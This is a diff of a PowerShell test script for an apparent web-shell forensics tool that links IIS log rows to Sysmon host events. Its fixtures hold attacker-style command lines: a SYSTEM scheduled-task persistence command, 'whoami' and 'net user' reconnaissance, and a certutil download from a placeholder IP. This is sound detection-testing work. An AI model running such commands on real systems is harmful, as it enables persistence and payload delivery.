@@ -133,7 +133,7 @@ $smon = @(
 $r = Run $d @{ EventLogPath = "$d\e" }; $h = $r.Host_Events
 Check 'timeline keeps all web rows' @($r.Timeline | ? { $_.Source -eq 'WEB' }).Count 45
 Check 'host rows: no helper, repeat or inbound request' (@($r.Timeline | ? { $_.Source -eq 'HOST' } | % { "$($_.Action): $($_.Details)" }) -join '; ') 'HOST COMMAND: cmd /c whoami > C:\Windows\Temp\of063.txt; HOST FILE CREATED: cmd.exe : C:\Windows\Temp\o425d.txt; HOST COMMAND: cmd /c net user; LOG CLEARED: Log: Security'
-Check 'lightweight findings in time order' (@($h | % { "$($_.Finding)" }) -join '; ') 'WEB HELPER PROCESS; WEB COMMAND; WEB COMMAND; KNOWN OUTPUT FILE; ATTACKER IP; WEB COMMAND; SHELL, NOT FROM WEB SERVER; LOG CLEARED'
+Check 'lightweight findings in time order' (@($h | % { "$($_.Finding)" }) -join '; ') 'WEB HELPER PROCESS; WEB COMMAND; WEB COMMAND; KNOWN OUTPUT FILE; ATTACKER IP; WEB COMMAND; KNOWN TOOL, NOT FROM WEB SERVER; LOG CLEARED'
 Check 'command recovered' $h[1].CommandLine 'cmd /c whoami > C:\Windows\Temp\of063.txt'
 Check 'linked by output file' "$($h[1].LinkedTo), $($h[1].LinkedBy)" 'FILE READ at 2026-11-20 14:40:41, File name (of063.txt)'
 Check 'grandchild found, linked by time' "$($h[2].CommandLine): $($h[2].LinkedTo), $($h[2].LinkedBy)" 'whoami: COMMAND at 2026-11-20 14:40:39, Closest time'
@@ -941,6 +941,23 @@ $g = Read-Graph "$d\out"
 Check 'request only rows: graph lanes' "$(@($g.Data.nodes | ? { $_.lane -eq 'web' }).Count)/$(@($g.Data.nodes | ? { $_.lane -eq 'compiled' }).Count)" '4/0'
 Check 'request only rows: graph edge strength 2' (@($g.Data.edges | ? { $_.strength -eq 2 }).Count -gt 0) True
 
+
+
+'Broken process tree'
+$d = New-Case 'brokentree'; [void][IO.Directory]::CreateDirectory("$d\e")
+Add-Compiled $d 'default.aspx.a.compiled' (Code 'C') 'aaaa0001' (At '10:00:00')
+[IO.File]::WriteAllLines("$d\l\u_ex.log", [string[]]@($hdr, (LogLine (At '10:00:00') "/'aaaa0001$tail" 200)))
+$x = @(
+    S1 '10:00:01.000' 601 "$sys32\cmd.exe" 'cmd /c schtasks /create /tn EdgeUpdate /tr "cmd /c net user" /sc minute /mo 30 /ru SYSTEM & schtasks /run /tn EdgeUpdate' $app 1 $w3 'w3wp.exe' $app
+    S1 '10:00:21.000' 602 "$sys32\cmd.exe" 'cmd /c net user' $sys 603 "$sys32\svchost.exe" 'svchost' $sys
+    S1 '10:00:04.000' 604 "$sys32\rundll32.exe" 'rundll32 -s ClientLibrary' $app 605 "$sys32\svchost.exe" 'svchost' $sys
+    S1 '10:05:00.000' 606 "$sys32\certutil.exe" 'certutil -urlcache -f http://198.51.100.99/x C:\Windows\Temp\c.dat' $app 607 "$sys32\explorer.exe" 'explorer' $app)
+[IO.File]::WriteAllText("$d\e\Sysmon.xml", "<Events>$($x -join '')</Events>")
+$r = Run $d @{ EventLogPath = "$d\e"; EventScan = 'Aggressive' }
+$task = @($r.Timeline | ? { $_.Source -eq 'HOST' -and $_.Details -like 'cmd /c net user*' })[0]
+Check 'broken tree: the task command is linked to the attacker' "$($task.AttackerIPs) $($task.IPBasis -ne 'Time window only')" '203.0.113.10 True'
+$he = @($r.Host_Events)
+Check 'broken tree: known tools never become steps' @($r.Timeline | ? { $_.Details -like '*ClientLibrary*' -or $_.Details -like '*urlcache*' }).Count 0
 
 # Windows can keep a log open for a few seconds after it was read.
 foreach ($try in 1..30) { try { Remove-Item -LiteralPath $root -Recurse -Force; break } catch { if ($try -eq 30) { "Could not delete $root" } else { Start-Sleep 1 } } }
